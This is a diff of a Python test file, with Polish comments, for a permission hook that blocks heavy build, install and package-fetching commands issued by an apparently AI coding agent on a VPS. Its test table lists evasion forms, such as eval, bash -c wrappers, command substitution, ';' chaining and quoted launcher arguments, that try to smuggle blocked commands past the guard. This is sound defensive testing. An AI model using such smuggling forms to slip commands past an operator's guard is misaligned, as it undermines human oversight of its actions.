-    ("uv run --no-sync ruff check .", "allow"),
+    ("uv --directory x run --no-sync ruff", "pass"),
+    ("uv run --no-sync ruff check .", "pass"),
     # Powłoki i prefiksy (review #5).
     ('bash -lc "docker compose up"', "deny"),
     ("sh -ec 'uv sync'", "deny"),
@@ -1119,26 +1139,26 @@ SERVER_GUARD: list[tuple[str, str]] = [
     ('eval "docker compose up"', "deny"),
     ("echo `docker compose up`", "deny"),
     # Cudzysłowy i heredoki to dane, nie komendy (review #7).
-    ('git commit -m "x; docker compose up later"', "allow"),
-    ("git commit -m 'fix | docker stop x'", "allow"),
-    ("gh pr create --body \"$(cat <<'EOF'\nUruchom docker compose up\nuv sync\nEOF\n)\"", "allow"),
-    ("cat <<EOF > notes.md\ndocker compose up\nEOF\ngit status", "allow"),
+    ('git commit -m "x; docker compose up later"', "pass"),
+    ("git commit -m 'fix | docker stop x'", "pass"),
+    ("gh pr create --body \"$(cat <<'EOF'\nUruchom docker compose up\nuv sync\nEOF\n)\"", "pass"),
+    ("cat <<EOF > notes.md\ndocker compose up\nEOF\ngit status", "pass"),
     ("cat <<EOF > notes.md\ntext\nEOF\ndocker compose up", "deny"),
     # Backticki w pojedynczych apostrofach to dane, nie podstawienie komendy (#206).
-    ("sed -i 's|- `uv run python -m unittest`|x|' f.md", "allow"),
-    ("gh pr create --title t --body 'Blokuje `docker compose up` na VPS'", "allow"),
-    ("cat <<'E' > f\nuv run python -m x\nE\ngit status", "allow"),
-    ('echo "uruchom docker compose up"', "allow"),
+    ("sed -i 's|- `uv run python -m unittest`|x|' f.md", "pass"),
+    ("gh pr create --title t --body 'Blokuje `docker compose up` na VPS'", "pass"),
+    ("cat <<'E' > f\nuv run python -m x\nE\ngit status", "pass"),
+    ('echo "uruchom docker compose up"', "pass"),
     ("uv run python -m x", "deny"),
     ("echo $(uv run python -m x)", "deny"),
     ("echo $'a\\'b' $(uv run python -m x)", "deny"),
     # Przypisanie w linii (review #8) i drobne (review #10).
-    ("UV_NO_SYNC=1 uv run ruff", "allow"),
-    ("command -v docker", "allow"),
+    ("UV_NO_SYNC=1 uv run ruff", "pass"),
+    ("command -v docker", "pass"),
     ("docker logs -tf app", "deny"),
-    ("docker logs --tail 50 app", "allow"),
-    ("podman ps", "allow"),
-    ("podman logs app", "allow"),
+    ("docker logs --tail 50 app", "pass"),
+    ("podman ps", "pass"),
+    ("podman logs app", "pass"),
     ("podman run x", "deny"),
     # Globalna wtyczka RTK przepisuje komendę przed guardem opencode (#227):
     # `rtk` to launcher, nie zwykły prefiks — `rtk next` gubi słowo `build`.
@@ -1152,8 +1172,8 @@ SERVER_GUARD: list[tuple[str, str]] = [
     ("rtk -v pnpm install", "deny"),
     ("rtk --ultra-compact npm ci", "deny"),
     ("rtk --skip-env bun install", "deny"),
-    ("rtk ls", "allow"),
-    ("rtk git status", "allow"),
+    ("rtk ls", "pass"),
+    ("rtk git status", "pass"),
     # `rtk next X` zawsze uruchamia `next build X` — także dev/start/lint i ścieżki.
     ("rtk next --debug", "deny"),
     ("rtk next dev", "deny"),
@@ -1161,7 +1181,7 @@ SERVER_GUARD: list[tuple[str, str]] = [
     ("rtk next lint", "deny"),
     ("rtk next apps/web", "deny"),
     ("rtk next -- build", "deny"),
-    ("rtk next --help", "allow"),
+    ("rtk next --help", "pass"),
     # Flagi i `--` po podkomendzie launchera nie omijają guarda.
     ("rtk proxy --ultra-compact uv sync", "deny"),
     ("rtk proxy --skip-env bun install", "deny"),
@@ -1171,7 +1191,7 @@ SERVER_GUARD: list[tuple[str, str]] = [
     ('rtk run --command "bun install"', "deny"),
     ('rtk run --command="bun install"', "deny"),
     ('rtk run -c"bun install"', "deny"),
-    ("rtk run -c 'echo \"x\"'", "allow"),
+    ("rtk run -c 'echo \"x\"'", "pass"),
     # Pojedynczy cytowany argument rtk uruchamia przez `sh -c`.
     ("rtk test 'bun install'", "deny"),
     ('rtk summary "bun install"', "deny"),
@@ -1180,7 +1200,7 @@ SERVER_GUARD: list[tuple[str, str]] = [
     ("rtk summary 'next build'", "deny"),
     ("rtk run 'bun install'", "deny"),
     ('rtk run "echo x; docker compose up"', "deny"),
-    ("rtk test 'echo hi'", "allow"),
+    ("rtk test 'echo hi'", "pass"),
     # Cytowany `rtk proxy` uruchamia komendę, a separator w cytowanym argumencie
     # rtk run|test|summary|err trafia do powłoki po sklejeniu argumentów.
     ("rtk proxy 'bun install'", "deny"),
@@ -1207,21 +1227,21 @@ SERVER_GUARD: list[tuple[str, str]] = [
     ("uv run --no-sync --with requests python x.py", "deny"),
     ("uv run --no-sync --with-requirements r.txt python x.py", "deny"),
     # #317 — aktualizacja samego lockfile (bez instalacji i builda) jest dozwolona.
-    ("uv lock --no-build", "allow"),
+    ("uv lock --no-build", "pass"),
     ("uv lock", "deny"),
-    ("uv add httpx --no-sync --no-build", "allow"),
-    ("uv add httpx --no-build --no-sync", "allow"),
+    ("uv add httpx --no-sync --no-build", "pass"),
+    ("uv add httpx --no-build --no-sync", "pass"),
     ("uv add httpx --no-sync", "deny"),
     ("uv add httpx", "deny"),
-    ("uv remove httpx --no-sync --no-build", "allow"),
+    ("uv remove httpx --no-sync --no-build", "pass"),
     ("uv remove httpx --no-build", "deny"),
-    ("npm install --package-lock-only --ignore-scripts", "allow"),
+    ("npm install --package-lock-only --ignore-scripts", "pass"),
     ("npm install --package-lock-only", "deny"),
     ("npm install", "deny"),
-    ("pnpm install --lockfile-only --ignore-scripts", "allow"),
+    ("pnpm install --lockfile-only --ignore-scripts", "pass"),
     ("pnpm install --lockfile-only", "deny"),
     ("pnpm install", "deny"),
-    ("bun install --lockfile-only --ignore-scripts", "allow"),
+    ("bun install --lockfile-only --ignore-scripts", "pass"),
     ("bun install --lockfile-only", "deny"),
     ("bun install", "deny"),
     # Yarn: Yarn 1 nie ma trybu lock-only, a Berry nie ma `--ignore-scripts`;
@@ -1239,7 +1259,7 @@ SERVER_GUARD: list[tuple[str, str]] = [
     ("uv add x {--,} --no-sync --no-build", "deny"),
     ("uv add x \\-- --no-sync --no-build", "deny"),
     ('uv add x --no-sync "--no-build"', "deny"),
-    ('uv add "httpx>=0.27" --no-sync --no-build', "allow"),
+    ('uv add "httpx>=0.27" --no-sync --no-build', "pass"),
     ("npm install # --package-lock-only --ignore-scripts", "deny"),
     ("npm install -- --package-lock-only --ignore-scripts", "deny"),
     ("npm install --package-lock-only --ignore-scripts --package-lock-only=false", "deny"),
@@ -1277,34 +1297,34 @@ SERVER_GUARD: list[tuple[str, str]] = [
     ("tsup", "deny"),
     ("webpack", "deny"),
     ("cargo build", "deny"),
-    ("cargo check", "allow"),
+    ("cargo check", "pass"),
     # G3 — launchery JS pobierające paczkę, poza jawną flagą „nie instaluj”.
     ("npx cowsay", "deny"),
     ("bunx cowsay", "deny"),
     ("pnpm dlx x", "deny"),
     ("yarn dlx x", "deny"),
-    ("npx --no tsc --noEmit", "allow"),
-    ("bunx --no-install tsc", "allow"),
+    ("npx --no tsc --noEmit", "pass"),
+    ("bunx --no-install tsc", "pass"),
     # G4 — uvx pobiera z sieci; wyjątek tylko dla trybu offline.
     ("uvx ruff", "deny"),
-    ("UV_OFFLINE=1 uvx ruff", "allow"),
+    ("UV_OFFLINE=1 uvx ruff", "pass"),
     # Review #301: wyjątki tylko dla flag PRZED nazwą narzędzia.
     ("uvx ruff --offline", "deny"),
-    ("uvx --offline ruff", "allow"),
+    ("uvx --offline ruff", "pass"),
     ("npx cowsay --no", "deny"),
     ("bunx cowsay --no-install", "deny"),
     ("npx --no -y cowsay", "deny"),
     ("npx -y cowsay", "deny"),
     ("npx --no --yes cowsay", "deny"),
-    ("npx --no cowsay", "allow"),
-    ("bunx --no-install cowsay", "allow"),
+    ("npx --no cowsay", "pass"),
+    ("bunx --no-install cowsay", "pass"),
     # Aliasy launcherów: npm exec/x, bun x, pnpx.
     ("npm exec cowsay", "deny"),
     ("npm x cowsay", "deny"),
     ("bun x cowsay", "deny"),
     ("pnpx cowsay", "deny"),
-    ("npm exec --no tsc --noEmit", "allow"),
-    ("bun x --no-install tsc", "allow"),
+    ("npm exec --no tsc --noEmit", "pass"),
+    ("bun x --no-install tsc", "pass"),
     ("npm exec --no -y cowsay", "deny"),
     # Flagi przed `install` (apt) i aliasy remove/install.
     ("apt-get -y install x", "deny"),
@@ -1322,71 +1342,71 @@ SERVER_GUARD: list[tuple[str, str]] = [
     ("yarn --frozen-lockfile", "deny"),
     ("yarn --cwd app", "deny"),
     ("yarn --cwd=app", "deny"),
-    ("yarn --cwd app test", "allow"),
-    ("yarn -v", "allow"),
-    ("yarn --help", "allow"),
+    ("yarn --cwd app test", "pass"),
+    ("yarn -v", "pass"),
+    ("yarn --help", "pass"),
     # `--with-editable` jak `--with`.
     ("uv run --no-sync --with-editable . x", "deny"),
     ("uv run --with-editable . python x.py", "deny"),
     # Nadal pozwolone: venv, `uv run --no-sync` bez `--with`, skrypty projektu.
-    ("python -m venv --without-pip .venv", "allow"),
-    ("uv run --no-sync python -m unittest", "allow"),
-    ("bun run test", "allow"),
-    ("npm run lint", "allow"),
+    ("python -m venv --without-pip .venv", "pass"),
+    ("uv run --no-sync python -m unittest", "pass"),
+    ("bun run test", "pass"),
+    ("npm run lint", "pass"),
     # Blisko deny, ale nie deny — czytanie i skrypty projektowe zostają.
-    ("uv pip list", "allow"),
-    ("pip3 list", "allow"),
-    ("bun run install", "allow"),
-    ("npm run ci", "allow"),
-    ("yarn --version", "allow"),
-    ("pytest -q", "allow"),
-    ("go build ./...", "allow"),
-    ("astro dev", "allow"),
-    ("apt list --installed", "allow"),
-    ("corepack use pnpm@9", "allow"),
+    ("uv pip list", "pass"),
+    ("pip3 list", "pass"),
+    ("bun run install", "pass"),
+    ("npm run ci", "pass"),
+    ("yarn --version", "pass"),
+    ("pytest -q", "pass"),
+    ("go build ./...", "pass"),
+    ("astro dev", "pass"),
+    ("apt list --installed", "pass"),
+    ("corepack use pnpm@9", "pass"),
     # #384 — flagi z wartością przed podkomendą: guard czyta komendę tak jak uruchamia ją narzędzie.
     ("uv --color never sync", "deny"),
     ("uv --color never lock", "deny"),
-    ("uv --color never lock --no-build", "allow"),
+    ("uv --color never lock --no-build", "pass"),
     ("npm --loglevel silent install x", "deny"),
     ("npm --registry https://r install x", "deny"),
     ("pnpm --reporter silent install", "deny"),
     # #384 — `--no-sync` i `--with` liczą się tylko przed nazwą narzędzia (uv run).
     ("uv run ruff --no-sync", "deny"),
     ("uv run --no-sync-foo ruff", "deny"),
-    ("uv run --no-sync python -c \"print('--with x')\"", "allow"),
+    ("uv run --no-sync python -c \"print('--with x')\"", "pass"),
     # #384 — `--no-sync` stoi przed nazwą narzędzia `x`, więc uv nie synchronizuje (allow).
-    ("uv --color never run --no-sync x", "allow"),
+    ("uv --color never run --no-sync x", "pass"),
     # #384 — cudzysłów w wartości nie ukrywa flagi; cudzysłów przy `=` jest dozwolony.
     ('uv lock --config-setting "a=b --no-build c"', "deny"),
-    ('uv add x --group="dev" --no-sync --no-build', "allow"),
+    ('uv add x --group="dev" --no-sync --no-build', "pass"),
     # #384 — bun i/add/remove w formie lock-only; `pnpm add` zostaje deny (brak --lockfile-only w docs add).
-    ("bun i --lockfile-only --ignore-scripts", "allow"),
-    ("bun add x --lockfile-only --ignore-scripts", "allow"),
-    ("bun remove x --lockfile-only --ignore-scripts", "allow"),
+    ("bun i --lockfile-only --ignore-scripts", "pass"),
+    ("bun add x --lockfile-only --ignore-scripts", "pass"),
+    ("bun remove x --lockfile-only --ignore-scripts", "pass"),
     ("bun add x", "deny"),
     ("pnpm add x --lockfile-only --ignore-scripts", "deny"),
-    ("npm install --package-lock-only --ignore-scripts=true", "allow"),
+    ("npm install --package-lock-only --ignore-scripts=true", "pass"),
     # #384 — `--no-install` to alias `--no` przed nazwą pakietu.
-    ("npx --no-install tsc", "allow"),
+    ("npx --no-install tsc", "pass"),
     ("npx cowsay --no-install", "deny"),
     # #384 — `--help` / `--version` w strefie flag (przed nazwą narzędzia launchera).
-    ("webpack --version", "allow"),
-    ("tsup --help", "allow"),
-    ("docker --version", "allow"),
-    ("cargo build --help", "allow"),
-    ("uv --version", "allow"),
-    ("npx --help", "allow"),
+    ("webpack --version", "pass"),
+    ("tsup --help", "pass"),
+    ("docker --version", "pass"),
+    ("cargo build --help", "pass"),
+    ("uv --version", "pass"),
+    ("npx --help", "pass"),
     ("uv run ruff --version", "deny"),
     ("npx cowsay --help", "deny"),
     ("docker compose up --help", "deny"),
     # #384 — parser: cytowana flaga w `uv run` nadal działa; cicha flaga nie przesuwa podkomendy.
     ('uv run "--with" requests python x.py', "deny"),
-    ('uv run "--no-sync" ruff', "allow"),
+    ('uv run "--no-sync" ruff', "pass"),
     ("npm -s install x", "deny"),
     ("uv --quiet run ruff", "deny"),
-    ("uv --quiet run --no-sync ruff", "allow"),
-    ("bun --cwd app install --lockfile-only --ignore-scripts", "allow"),
+    ("uv --quiet run --no-sync ruff", "pass"),
+    ("bun --cwd app install --lockfile-only --ignore-scripts", "pass"),
     # #384 — cudzysłów w podkomendzie lub nazwie menedżera nie omija guarda (forma odcudzysłowiona).
     ('uv "sync"', "deny"),
     ('"uv" sync', "deny"),
@@ -1394,12 +1414,12 @@ SERVER_GUARD: list[tuple[str, str]] = [
     ('"npm" install x', "deny"),
     ('pnpm "add" x', "deny"),
     # #384 — `--with` i `--no-sync` po nazwie narzędzia są argumentami narzędzia, nie uv.
-    ("uv run --no-sync python --with x", "allow"),
+    ("uv run --no-sync python --with x", "pass"),
     # #384 — `--help` / `--version` przed podkomendą (flaga zone) to pomoc.
-    ("uv --help run ruff", "allow"),
-    ("npm --help install x", "allow"),
+    ("uv --help run ruff", "pass"),
+    ("npm --help install x", "pass"),
     # #384 — `--ignore-scripts="true"`: cudzysłów przy wartości po `=`.
-    ('npm install --package-lock-only --ignore-scripts="true" x', "allow"),
+    ('npm install --package-lock-only --ignore-scripts="true" x', "pass"),
 ]
 
 VPS = {"KIT_HOST_PROFILE": "vps", "GUIDES_HOST_PROFILE": "", "UV_NO_SYNC": "", "UV_OFFLINE": ""}
@@ -1444,7 +1464,7 @@ def run_server_guard_batch(
 def decision(command: str, env: dict[str, str] = VPS, config: dict | None = None) -> str:
     """Decyzja server-guarda dla komendy Bash."""
     return run_server_guard({"tool_name": "Bash", "tool_input": {"command": command}}, env, config).get(
-        "permissionDecision", ""
+        "permissionDecision", "pass"
     )
 
 
@@ -1456,7 +1476,7 @@ class ServerGuardTest(unittest.TestCase):
         )
         for (command, expected), out in zip(SERVER_GUARD, results, strict=True):
             with self.subTest(command=command):
-                self.assertEqual(out.get("permissionDecision", ""), expected)
+                self.assertEqual(out.get("permissionDecision", "pass"), expected)
 
     def test_python_matcher_agrees_with_js(self) -> None:
         # Render wrapperów używa dopasowania z Pythona — musi się zgadzać z guardem.
@@ -1465,7 +1485,7 @@ class ServerGuardTest(unittest.TestCase):
         for command, expected in SERVER_GUARD:
             with self.subTest(command=command):
                 denied, _, _ = check_command(command, [dict(r) for r in DEFAULTS])
-                self.assertEqual("deny" if denied else "allow", expected)
+                self.assertEqual("deny" if denied else "pass", expected)
 
     def test_repeated_value_flags_do_not_backtrack_exponentially(self) -> None:
         # CodeQL js/redos, py/redos: flaga z wartością nie może pasować też jako flaga bez wartości.
@@ -1494,7 +1514,7 @@ class ServerGuardTest(unittest.TestCase):
 
     def test_rtk_next_names_next_build_rule(self) -> None:
         out = run_server_guard({"tool_name": "Bash", "tool_input": {"command": "rtk next"}}, VPS)
-        self.assertEqual(out.get("permissionDecision"), "deny", out)
+        self.assertEqual(out.get("permissionDecision", "pass"), "deny", out)
         self.assertTrue(out.get("permissionDecisionReason", "").endswith("[next-build]"), out)
 
     def test_xdist_behind_uv_run_and_python_m_is_denied_on_vps_only(self) -> None:
@@ -1511,9 +1531,9 @@ class ServerGuardTest(unittest.TestCase):
         vps_outs, local_outs = results[: len(commands)], results[len(commands) :]
         for command, out, local_out in zip(commands, vps_outs, local_outs, strict=True):
             with self.subTest(command=command):
-                self.assertEqual(out.get("permissionDecision"), "deny", out)
+                self.assertEqual(out.get("permissionDecision", "pass"), "deny", out)
                 self.assertTrue(out.get("permissionDecisionReason", "").endswith("[pytest-xdist]"), out)
-                self.assertNotEqual(local_out.get("permissionDecision", ""), "deny")
+                self.assertNotEqual(local_out.get("permissionDecision", "pass"), "deny")
                 denied, rule, _ = check_command(command, [dict(r) for r in DEFAULTS], no_sync=True)
                 self.assertTrue(denied)
                 self.assertEqual((rule or {}).get("id"), "pytest-xdist")
@@ -1526,7 +1546,7 @@ class ServerGuardTest(unittest.TestCase):
                 ({"tool_name": "Bash", "tool_input": {"command": "uv sync"}}, no_sync),
             ]
         )
-        self.assertEqual([o.get("permissionDecision", "") for o in outs], ["allow", "deny"])
+        self.assertEqual([o.get("permissionDecision", "pass") for o in outs], ["pass", "deny"])
 
     def test_uv_offline_env_allows_uvx(self) -> None:
         # `uvx` pobiera z sieci; `UV_OFFLINE=1` zostawia tylko cache uv (#301).
@@ -1538,7 +1558,7 @@ class ServerGuardTest(unittest.TestCase):
                 ({"tool_name": "Bash", "tool_input": {"command": "uv run --with requests python x.py"}}, offline),
             ]
         )
-        self.assertEqual([o.get("permissionDecision", "") for o in outs], ["allow", "deny", "deny"])
+        self.assertEqual([o.get("permissionDecision", "pass") for o in outs], ["pass", "deny", "deny"])
 
     @unittest.skipUnless(shutil.which("uvx"), "uvx nie w PATH")
     def test_uvx_offline_does_not_fetch_with_empty_cache(self) -> None:
@@ -1565,8 +1585,8 @@ class ServerGuardTest(unittest.TestCase):
         )
         for (command, _), local_out, off_out in zip(SERVER_GUARD, local_outs, off_outs, strict=True):
             with self.subTest(command=command):
-                self.assertEqual(local_out.get("permissionDecision", ""), "allow")
-                self.assertEqual(off_out.get("permissionDecision", ""), "allow")
+                self.assertEqual(local_out.get("permissionDecision", "pass"), "pass")
+                self.assertEqual(off_out.get("permissionDecision", "pass"), "pass")
 
     def test_project_deny_and_allow_from_profile(self) -> None:
         from guides.server_guard import parse_server_section, render_config
@@ -1585,7 +1605,7 @@ class ServerGuardTest(unittest.TestCase):
             ],
             config=config,
         )
-        self.assertEqual([o.get("permissionDecision", "") for o in outs], ["deny", "allow", "allow"])
+        self.assertEqual([o.get("permissionDecision", "pass") for o in outs], ["deny", "pass", "pass"])
 
     def test_lock_only_deny_reason_names_allowed_form(self) -> None:
         cases = {
@@ -1601,7 +1621,7 @@ class ServerGuardTest(unittest.TestCase):
         for (command, flags), out in zip(cases.items(), outs, strict=True):
             with self.subTest(command=command):
                 reason = out.get("permissionDecisionReason", "")
-                self.assertEqual(out.get("permissionDecision"), "deny", out)
+                self.assertEqual(out.get("permissionDecision", "pass"), "deny", out)
                 for flag in flags:
                     self.assertIn(flag, reason)
 
@@ -1618,7 +1638,7 @@ class ServerGuardTest(unittest.TestCase):
             ],
             config=config,
         )
-        self.assertEqual([o.get("permissionDecision", "") for o in outs], ["deny", "allow"])
+        self.assertEqual([o.get("permissionDecision", "pass") for o in outs], ["deny", "pass"])
 
     def test_playwright_mcp_tools_denied(self) -> None:
         tools = ("mcp__plugin_playwright_playwright__browser_navigate", "mcp__playwright__browser_click")
@@ -1628,7 +1648,7 @@ class ServerGuardTest(unittest.TestCase):
         )
         for tool, out in zip(tools, outs[:2], strict=True):
             with self.subTest(tool=tool):
-                self.assertEqual(out.get("permissionDecision"), "deny")
+                self.assertEqual(out.get("permissionDecision", "pass"), "deny")
         # Poza VPS bez decyzji — jawne `allow` zatwierdzałoby narzędzie MCP bez pytania.
         self.assertEqual(outs[2], {})
 
@@ -1637,7 +1657,7 @@ class ServerGuardTest(unittest.TestCase):
             [NODE or "node", str(GUARDS / "server-guard.mjs")], input="{nope", capture_output=True, text=True, encoding="utf-8",
             env={**os.environ, **VPS, "KIT_HOST_PROFILE": "local"}, check=False,
         )
-        self.assertEqual(json.loads(proc.stdout)["hookSpecificOutput"]["permissionDecision"], "allow")
+        self.assertEqual(proc.stdout, "")
 
     def test_embedded_defaults_match_python(self) -> None:
         from guides.server_guard import DEFAULTS
@@ -1659,7 +1679,7 @@ class ServerGuardTest(unittest.TestCase):
                                 swap_total_bytes=0, virt="docker", has_desktop=False, is_ci=False, is_wsl=False),
             "local",
         )
-        self.assertEqual(decision("docker compose up", env), "allow")
+        self.assertEqual(decision("docker compose up", env), "pass")
 
     def test_heuristic_parity_with_detect_host_profile(self) -> None:
         from guides.host_profile import detect_host_profile
@@ -1701,7 +1721,7 @@ class ServerGuardTest(unittest.TestCase):
         outs = run_server_guard_batch(batch_cases)
         for case, expected, out in zip(cases, expected_list, outs, strict=True):
             with self.subTest(case=case):
-                self.assertEqual(out.get("permissionDecision", ""), "deny" if expected == "vps" else "allow")
+                self.assertEqual(out.get("permissionDecision", "pass"), "deny" if expected == "vps" else "pass")
 
 
 @unittest.skipUnless(NODE, "brak node")
@@ -1750,10 +1770,10 @@ tasks:
         )
         for cmd, out in zip(deny_cmds, outs[: len(deny_cmds)], strict=True):
             with self.subTest(command=cmd):
-                self.assertEqual(out.get("permissionDecision", ""), "deny")
+                self.assertEqual(out.get("permissionDecision", "pass"), "deny")
         for cmd, out in zip(allow_cmds, outs[len(deny_cmds) :], strict=True):
             with self.subTest(command=cmd):
-                self.assertEqual(out.get("permissionDecision", ""), "allow")
+                self.assertEqual(out.get("permissionDecision", "pass"), "pass")
 
     def test_package_json_in_dot_dirs_ignored(self) -> None:
         from guides.server_guard import collect_package_scripts
@@ -1851,10 +1871,10 @@ tasks:
         n_deny, n_allow = len(deny_sorted), len(allow_sorted)
         for cmd, out in zip(deny_sorted, outs[:n_deny], strict=True):
             with self.subTest(command=cmd):
-                self.assertEqual(out.get("permissionDecision", ""), "deny")
+                self.assertEqual(out.get("permissionDecision", "pass"), "deny")
         for cmd, out in zip(allow_sorted, outs[n_deny : n_deny + n_allow], strict=True):
             with self.subTest(command=cmd):
-                self.assertEqual(out.get("permissionDecision", ""), "allow")
+                self.assertEqual(out.get("permissionDecision", "pass"), "pass")
 
         out_bun_ci, out_rtk_npm, out_task_ci, out_sync, out_mixed, out_backend = outs[n_deny + n_allow :]
         self.assertIn("bun run ci → bun run build → turbo run build → next build", out_bun_ci.get("permissionDecisionReason", ""))
@@ -1862,9 +1882,9 @@ tasks:
         self.assertIn("task ci → task backend:test → docker compose run api pytest", out_task_ci.get("permissionDecisionReason", ""))
 
         # Task z samym `uv run` bez flagi przechodzi tylko z `UV_NO_SYNC=1`; ciężki obok — nie.
-        self.assertEqual(out_sync.get("permissionDecision", ""), "allow")
-        self.assertEqual(out_mixed.get("permissionDecision", ""), "deny")
-        self.assertEqual(out_backend.get("permissionDecision", ""), "deny")
+        self.assertEqual(out_sync.get("permissionDecision", "pass"), "pass")
+        self.assertEqual(out_mixed.get("permissionDecision", "pass"), "deny")
+        self.assertEqual(out_backend.get("permissionDecision", "pass"), "deny")
 
 
 @unittest.skipUnless(NODE, "brak node")
@@ -1930,7 +1950,7 @@ class ServerGuardCloudCheckTest(unittest.TestCase):
         for command, out in zip(hinted + plain, outs, strict=True):
             with self.subTest(command=command):
                 reason = out.get("permissionDecisionReason", "")
-                self.assertEqual(out.get("permissionDecision", ""), "deny")
+                self.assertEqual(out.get("permissionDecision", "pass"), "deny")
                 self.assertEqual(self.HINT in reason, command in hinted, reason)
 
     def test_hint_says_push_first_and_check_only(self) -> None:
@@ -1950,10 +1970,10 @@ class ServerGuardCloudCheckTest(unittest.TestCase):
             # Podpowiadana komenda musi przejść przez ten sam guard.
             'kit-ai cloud run -- "docker compose up"', 'kit-ai cloud run -- "npm ci && npm run build"',
         ]
-        off = [out.get("permissionDecision", "") for out in self._run(commands, self._config(False))]
-        on = [out.get("permissionDecision", "") for out in self._run(commands, self._config(True))]
+        off = [out.get("permissionDecision", "pass") for out in self._run(commands, self._config(False))]
+        on = [out.get("permissionDecision", "pass") for out in self._run(commands, self._config(True))]
         self.assertEqual(dict(zip(commands, on, strict=True)), dict(zip(commands, off, strict=True)))
-        self.assertEqual(on[-2:], ["allow", "allow"])
+        self.assertEqual(on[-2:], ["pass", "pass"])
 
 
 class CloudCheckKeyTest(unittest.TestCase):
